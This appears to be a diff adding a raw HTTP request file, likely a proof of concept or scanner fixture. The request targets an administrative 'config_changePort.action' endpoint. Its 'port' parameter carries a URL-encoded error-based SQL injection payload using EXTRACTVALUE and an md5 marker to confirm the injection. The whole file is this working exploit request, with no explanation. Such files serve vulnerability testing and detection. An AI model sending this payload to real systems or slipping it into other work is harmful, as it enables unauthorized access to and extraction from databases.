@@ -1,0 +1,5 @@
+POST /admin/config_changePort.action HTTP/1.1
+Host: 
+Content-Type: application/x-www-form-urlencoded
+
+port=1%27%20XOR%20EXTRACTVALUE(1,CONCAT(0x7e,md5(11029),0x7e))%20XOR%20%271%27=%271&httpsPort=631
